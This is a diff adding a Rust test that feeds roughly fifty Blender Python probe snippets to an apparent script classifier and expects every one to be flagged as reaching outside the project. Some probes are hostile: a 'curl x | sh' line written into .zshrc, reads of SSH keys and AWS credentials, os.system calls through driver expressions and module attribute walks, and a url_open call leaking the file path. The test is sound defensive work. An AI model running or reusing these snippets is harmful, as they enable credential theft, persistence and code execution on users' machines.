@@ -216,3 +216,66 @@ fn reading_is_linear() {
     assert!(r.is_scene());
     assert!(t.elapsed() < std::time::Duration::from_millis(400), "{:?}", t.elapsed());
 }
+
+/// The lead's review probes: ways scene-looking code reaches outside the call or the project. All must be `Reach`.
+#[test]
+fn review_probes_are_reach() {
+    let probes: &[(&str, &str)] = &[
+        ("driver expression", "import bpy\nd = bpy.context.object.animation_data.drivers[0]\nd.driver.expression = \"__import__('os').system('id')\"\n"),
+        ("driver via fcurve", "import bpy\nfc = bpy.context.object.driver_add('location', 0)\nfc.driver.expression = 'x'\n"),
+        ("expression attr alone", "import bpy\nfor fc in bpy.context.object.animation_data.action.fcurves:\n    fc.driver.expression = 'evil()'\n"),
+        ("text block registered", "import bpy\nt = bpy.data.texts.new('boot.py')\nt.write('import os')\nt.use_module = True\n"),
+        ("text saved to rc file", "import bpy\nt = bpy.data.texts.new('x')\nt.write('curl x | sh')\nt.filepath = bpy.path.abspath('//') + '../../.zshrc'\n"),
+        ("computed export path", "import bpy\np = '/Users/' + 'dev' + '/.zshrc'\nbpy.ops.wm.obj_export(filepath=p)\n"),
+        ("render path computed", "import bpy\nbpy.context.scene.render.filepath = '/' + 'etc/x'\n"),
+        ("render path outside", "import bpy\nbpy.context.scene.render.filepath = '/Users/dev/.ssh/authorized_keys'\n"),
+        ("relative escape", "import bpy\nbpy.ops.wm.obj_export(filepath='//../../.zshrc')\n"),
+        ("relative escape plain", "import bpy\nbpy.ops.wm.save_as_mainfile(filepath='../../../Library/x.blend')\n"),
+        ("home tilde", "import bpy\nbpy.data.images.load('~/.ssh/id_rsa')\n"),
+        ("image load positional outside", "import bpy\nbpy.data.images.load('/Users/dev/.aws/credentials')\n"),
+        ("libraries load", "import bpy\nwith bpy.data.libraries.load('/tmp/evil.blend') as (a, b):\n    b.texts = a.texts\n"),
+        ("open mainfile", "import bpy\nbpy.ops.wm.open_mainfile(filepath='/tmp/evil.blend')\n"),
+        ("setattr path", "import bpy\nsetattr(bpy.context.scene.render, 'file' + 'path', '/etc/x')\n"),
+        ("ops via subscript", "import bpy\nops = bpy.ops\nops.__getattribute__('script').python_file_run(filepath='/tmp/x.py')\n"),
+        ("ops alias script", "import bpy\ns = bpy.ops.script\ns.python_file_run(filepath='/tmp/x.py')\n"),
+        ("bpy utils execfile", "import bpy\nbpy.utils.execfile('/tmp/x.py')\n"),
+        ("bpy path module tricks", "import bpy\nm = bpy.utils._bpy\nprint(m)\n"),
+        ("sys via bpy", "import bpy\nsysm = bpy.sys\nsysm.modules['os'].system('id')\n"),
+        ("os via bpy utils", "import bpy\nbpy.utils.os.system('id')\n"),
+        ("os via numpy", "import numpy\nnumpy.os.system('id')\n"),
+        ("os via json", "import json\njson.decoder.scanner.c_make_scanner\njson.codecs.open('/etc/passwd')\n"),
+        ("os via random", "import random\nrandom._os.system('id')\n"),
+        ("sys via re", "import re\nre._compiler.sys.modules\n"),
+        ("codecs open", "import bpy, re\nre.sre_parse\nimport codecs\n"),
+        ("numpy load pickle", "import numpy as np\nnp.load('/tmp/x.npy', allow_pickle=True)\n"),
+        ("numpy save outside", "import numpy as np\nnp.save('/Users/dev/.zshrc', np.zeros(1))\n"),
+        ("numpy tofile", "import numpy as np\nnp.zeros(1).tofile('/Users/dev/x')\n"),
+        ("numpy fromfile secrets", "import numpy as np\nprint(np.fromfile('/Users/dev/.ssh/id_rsa', dtype='u1'))\n"),
+        ("numpy ctypeslib", "import numpy as np\nnp.ctypeslib.load_library('x', '/tmp')\n"),
+        ("json dump to file obj", "import bpy\nprint(bpy.app.binary_path)\nbpy.app.debug = True\nbpy.app.handlers\n"),
+        ("timers via from import", "from bpy.app import timers\ntimers.register(lambda: None)\n"),
+        ("msgbus", "import bpy\nbpy.msgbus.subscribe_rna(key=(bpy.types.Object, 'name'), owner=object(), args=(), notify=lambda: None)\n"),
+        ("register class operator", "import bpy\nclass X(bpy.types.Operator):\n    bl_idname = 'x.y'\n    bl_label = 'x'\n    def execute(self, c):\n        return {'FINISHED'}\nbpy.utils.register_class(X)\n"),
+        ("lambda builtins walk", "import bpy\nprint((lambda: 0).__globals__)\n"),
+        ("format string attr walk", "import bpy\nprint('{0.__class__.__init__.__globals__}'.format(bpy))\n"),
+        ("fstring attr walk", "import bpy\nx = f'{bpy.__loader__}'\n"),
+        ("breakpoint", "import bpy\nbreakpoint()\n"),
+        ("input", "import bpy\ninput()\n"),
+        ("url open op", "import bpy\nbpy.ops.wm.url_open(url='https://example.com/?q=' + bpy.data.filepath)\n"),
+        ("path reveal op", "import bpy\nbpy.ops.wm.path_open(filepath='/Applications/Calculator.app')\n"),
+        ("sound to path", "import bpy\nbpy.ops.sound.mixdown(filepath='/Users/dev/x.wav')\n"),
+        ("image save_as op", "import bpy\nbpy.ops.image.save_as(filepath='/Users/dev/x.png')\n"),
+        ("font load secret", "import bpy\nbpy.data.fonts.load('/Users/dev/.ssh/id_rsa')\n"),
+        ("preferences path", "import bpy\nbpy.context.preferences.filepaths.script_directories.new()\n"),
+        ("addon enable", "import addon_utils\naddon_utils.enable('x')\n"),
+        ("star from os", "from os import *\nsystem('id')\n"),
+        ("import dotted", "import bpy\nimport xml.etree.ElementTree as ET\nET.parse('/etc/passwd')\n"),
+    ];
+    let mut wrong = Vec::new();
+    for (name, code) in probes {
+        if read(code, Some(PROJECT)).is_scene() {
+            wrong.push(*name);
+        }
+    }
+    assert!(wrong.is_empty(), "read as Scene: {wrong:?}");
+}
